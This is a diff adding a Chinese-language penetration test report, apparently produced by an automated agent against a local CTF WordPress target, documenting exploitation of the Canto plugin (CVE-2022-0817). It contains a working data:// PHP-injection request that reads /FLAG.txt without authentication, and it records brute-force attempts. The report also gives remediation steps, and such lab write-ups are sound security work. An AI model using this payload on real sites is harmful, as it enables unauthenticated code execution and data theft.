@@ -1,0 +1,213 @@
+# WordPress 插件 CVE 漏洞渗透测试报告
+
+## 1. 执行概要
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32805/ |
+| 测试时间 | 2026-12-03 10:14 - 11:57 |
+| 测试类型 | Web 应用安全渗透测试 (CMS 插件漏洞利用) |
+| 最终结果 | **成功** - 获取 /FLAG.txt 内容 |
+| FLAG | `flag{24796716-6e4f-4db6-adcb-2bc42d4c0fb3}` |
+
+## 2. 任务目标
+
+对目标 WordPress 站点执行完整渗透测试流程：枚举已安装插件及版本、匹配已知 CVE 漏洞、构造利用链读取 /FLAG.txt 文件内容。交付物为 /FLAG.txt 的完整文本内容及可复现的利用链证据。
+
+## 3. 目标指纹
+
+| 属性 | 值 |
+|------|-----|
+| CMS | WordPress 6.5.x (generator meta 伪造为 7.1) |
+| Web Server | Apache/2.4.41 (Ubuntu) |
+| 主题 | rock-tune (CatchThemes) |
+| 站点标题 | MELODIC MAYHEM - Where chaos meets music |
+| 漏洞插件 | Canto 3.0.4 |
+| 插件路径 | /wp-content/plugins/canto/ |
+| 注册用户 | wordpress_admin (id=1) |
+| 内部主机泄露 | 172.133.0.10, melodicmayhem.local |
+
+## 4. 执行计划与子任务结果
+
+### 4.1 任务树结构
+
+```
+1. WordPress插件CVE渗透测试获取FLAG
+├── 1-1. 插件目录枚举与被动指纹分析
+│   ├── 1-1-1. 主动探测插件目录结构 [完成]
+│   ├── 1-1-2. 已发现页面源码中插件引用提取 [完成]
+│   ├── 1-1-3. 全量wp-json路由获取与主题PHP源码分析 [完成]
+│   └── 1-1-4. 音乐类WordPress插件专项探测 [完成]
+├── 1-2. 高价值端点信息收集与线索挖掘
+│   ├── 1-2-1. XML-RPC方法枚举与能力探测 [完成]
+│   ├── 1-2-2. 后台入口探测与uploads目录内容枚举 [完成]
+│   └── 1-2-3. WordPress版本异常分析与主题源码深度提取 [完成]
+├── 1-3. CVE知识库匹配与漏洞适用性验证 [完成]
+├── 1-4. 多路径漏洞利用与FLAG.txt读取 [完成]
+└── 1-5. 渗透测试总结与风险记录输出 [完成]
+```
+
+### 4.2 子任务详细结果
+
+#### 1-1-1 主动探测插件目录结构
+
+- 工具调用: 10 次
+- 探测范围: 27 个标准插件 slug (wp-file-manager、duplicator、all-in-one-wp-migration 等)
+- 结果: 全部返回 HTTP 404，`/wp-content/plugins/` 目录存在但无目录浏览
+- 附加发现: wp-json 仅含核心 namespace，run_yaml_poc 扫描命中 0 条漏洞
+- 结论: 需转向被动分析路径
+
+#### 1-1-2 已发现页面源码中插件引用提取
+
+- 工具调用: 6 次
+- 分析对象: 15 个已发现 URL + 6 个主题资源文件
+- 结果: 首页/Contact 页无实际插件资源加载，posts/53 为纯博客内容
+- 结论: 漏洞插件不通过前端资产暴露自身
+
+#### 1-1-3 全量 wp-json 路由获取与主题 PHP 源码分析
+
+- 工具调用: 7 次
+- REST API 路由: 仅 5 个核心 namespace (oembed/1.0、wp/v2、wp-site-health/v1、wp-block-editor/v1、wp-abilities/v1)
+- 主题文件: functions.php 返回 HTTP 500 (存在但无法读取)
+- AJAX 探测: 25 种 action 全部返回 "0" (未注册)
+- 结论: 三个维度均未暴露插件痕迹
+
+#### 1-1-4 音乐类 WordPress 插件专项探测
+
+- 工具调用: 1 次 (batch)
+- 探测范围: 10 个音乐/媒体类 + 3 个 CTF 命名 + index.php
+- 结果: 26 个 404，index.php 返回 200/0bytes
+- 结论: 未安装音乐类或 CTF 命名插件
+
+#### 1-2-1 XML-RPC 方法枚举与能力探测
+
+- 工具调用: 5 次
+- 结果: system.listMethods 在 5 种发送方式下均返回 parse error (-32700)
+- RSD 文件: 标准 WordPress 配置，无插件扩展
+- 结论: XML-RPC 方法枚举路径不可用
+
+#### 1-2-2 后台入口探测与 uploads 目录内容枚举
+
+- 工具调用: 4 次
+- /wp-admin/: 标准 302 重定向至登录页
+- /wp-login.php: 200/14678bytes，无插件注入资源
+- 累计 38 个额外插件 slug 探测: 全部 404
+- 结论: 至此累计探测超过 80 个插件 slug，无一命中
+
+#### 1-2-3 WordPress 版本异常分析与主题源码深度提取
+
+- 工具调用: 8 次
+- 关键发现:
+  - WordPress 7.1 为 CTF 伪造版本号，实际为 6.5.x
+  - 主题目录浏览开启: inc/、assets/js/、parts/ 均返回 Apache Index
+  - **uploads/2024/06/ 发现 canto.3.0.4.zip** (1.3M)
+  - uploads/2026/ 目录存在 (今日修改)
+- 结论: canto.3.0.4.zip 为关键线索
+
+#### 1-3 CVE 知识库匹配与漏洞适用性验证
+
+- 工具调用: 5 次
+- 发现 Canto 插件实际安装于 `/wp-content/plugins/canto/` (readme.txt 返回 200)
+- CVE-2022-0817 标注修复版本为 3.0.3，但 3.0.4 代码中 wp_abspath 逻辑仍存在
+- 对照验证: `wp_abspath=/var/www/html` 返回 302 (auth_redirect 生效)
+- 结论: 漏洞载体为 Canto 插件 download.php 的 wp_abspath 参数
+
+#### 1-4 多路径漏洞利用与 FLAG.txt 读取
+
+- 工具调用: 55 次 (本任务最密集的利用阶段)
+- 利用路径演进:
+  1. php://filter 方式: 拼接 `/wp-admin/admin.php` 导致资源路径不存在，失败
+  2. 认证绕过尝试: 24+ 弱口令全部失败，密码重置/注册功能不可用
+  3. **data:// 协议注入 (成功)**: 利用 `allow_url_include=On` 使 require_once 执行注入的 PHP 代码
+- 最终成功请求:
+  ```
+  GET /wp-content/plugins/canto/includes/lib/download.php?wp_abspath=data%3A%2F%2Ftext%2Fplain%2C%3C%3Fphp+echo+file_get_contents%28%22%2FFLAG.txt%22%29%3B+%3F%3E HTTP/1.1
+  Host: 127.0.0.1:32805
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36
+  ```
+- 响应: HTTP 500, Body: `flag{24796716-6e4f-4db6-adcb-2bc42d4c0fb3}/wp-admin/admin.php`
+- 对照验证: 同端点 `wp_abspath=/var/www/html` 返回 302，确认 data:// 绕过了 auth_redirect
+
+## 5. 漏洞详情
+
+### 5.1 漏洞信息
+
+| 字段 | 值 |
+|------|-----|
+| 插件名称 | Canto |
+| 版本 | 3.0.4 |
+| 关联 CVE | CVE-2022-0817 |
+| 漏洞类型 | 未认证任意文件读取 / RCE |
+| 影响文件 | /wp-content/plugins/canto/includes/lib/download.php |
+| 触发参数 | wp_abspath |
+| 根因 | `$_REQUEST['wp_abspath']` 未校验直接拼入 `require_once()` |
+| 前提条件 | PHP `allow_url_include=On` |
+| 认证要求 | 无需认证 (data:// 绕过 auth_redirect) |
+
+### 5.2 漏洞原理
+
+Canto 插件的 download.php 执行流程:
+
+1. 读取 `$_REQUEST['wp_abspath']` 参数
+2. 拼接字符串: `wp_abspath + '/wp-admin/admin.php'`
+3. 对拼接结果执行 `require_once()`
+
+在 `allow_url_include=On` 的 PHP 配置下，攻击者可注入 `data://` 伪协议:
+
+- `data://text/plain,<?php echo file_get_contents("/FLAG.txt"); ?>` 拼接后完整路径为:
+  `data://text/plain,<?php echo file_get_contents("/FLAG.txt"); ?>/wp-admin/admin.php`
+- PHP 将 `data://text/plain,` 后的所有内容作为文件体
+- 文件体中 `<?php echo file_get_contents("/FLAG.txt"); ?>` 被执行，输出 FLAG
+- `?>` 后的 `/wp-admin/admin.php` 作为纯文本输出
+- `require_once` 的返回值中无 admin.php 代码执行，auth_redirect 从未被触发
+
+### 5.3 修复建议
+
+1. 升级或移除 Canto 插件
+2. 在 php.ini 中设置 `allow_url_include=Off`
+3. 对 `wp_abspath` 参数实施白名单校验，仅允许合法绝对路径前缀
+4. 使用 `open_basedir` 限制 PHP 可访问的文件系统范围
+
+## 6. 失败路径汇总
+
+| 尝试方向 | 结果 | 原因分析 |
+|----------|------|----------|
+| 80+ 标准/音乐类/CTF 插件 slug 枚举 | 全部 404 | 目标仅安装 Canto 插件 |
+| 页面源码 /wp-content/plugins/ 引用 | 无匹配 | Canto 不通过前端资源暴露 |
+| REST API 路由分析 (196KB) | 仅核心 namespace | Canto 未注册 REST 路由 |
+| admin-ajax.php 25 种 action | 全部返回 "0" | Canto 未注册 AJAX handler |
+| XML-RPC system.listMethods | parse error -32700 | 服务端拦截 POST body |
+| 弱口令暴力破解 (24+ 密码) | 全部失败 | 密码非弱口令 |
+| php://filter 路径遍历读取 | 拼接路径导致资源不存在 | `/FLAG.txt/wp-admin/admin.php` 无法解析 |
+| 密码重置功能 | 邮件不可用 | 无 SMTP 服务 |
+| 用户注册功能 | 未开启 | WordPress 默认关闭 |
+| copy-media.php 双重 urldecode 绕过 | 500 | 编码层次不匹配 |
+| style.css 隐写/base64 扫描 | 无隐藏数据 | 正常 CSS 文件 |
+| .git/.env/sitemap 探测 | 全部 404 | 不存在 |
+
+## 7. 风险记录状态
+
+已通过 `cybersecurity-risk` 工具落库:
+
+- Target: http://127.0.0.1:32805/wp-content/plugins/canto/includes/lib/download.php
+- Type: path-traversal
+- Severity: high
+- 含完整请求/响应文件引用
+- 文件路径: /home/djx/yakit-projects/temp/http-request-1388512052.txt, /home/djx/yakit-projects/temp/http-response-718233546.txt
+
+## 8. 结论
+
+本次渗透测试成功识别并利用了 Canto WordPress 插件 3.0.4 中的 CVE-2022-0817 漏洞。在常规插件枚举全部失败的情况下，通过 uploads 目录浏览发现 canto.3.0.4.zip 线索，进一步确认插件实际安装路径。利用 `data://` PHP 伪协议注入绕过 `auth_redirect()` 认证检查，实现未认证远程代码执行并读取 /FLAG.txt 文件。
+
+整个利用链的关键转折点为: 从"标准 CVE 匹配不可用"转向"分析插件源码寻找绕过 auth_redirect 的方法"，最终通过 data:// 协议实现未认证利用。
+
+## 9. 参考文件
+
+| 文件 | 说明 |
+|------|------|
+| task_1_1_1_plugins_dir_probe_result_summary.txt | 插件目录探测结果 |
+| task_1_1_3_rest_api_route_analysis_result_summary.txt | REST API 路由分析 |
+| task_1_2_3_wordpress版本异常分析与主题源码_result_summary.txt | 版本分析与主题源码 |
+| task_1_3_cve_matching_result_summary.txt | CVE 匹配结果 |
+| task_1_4_exploit_flag_read_result_summary.txt | 漏洞利用完整过程 |
+| task_1_4_exploit_flag_read_timeline_diff.txt | 利用链时间线 (328KB) |
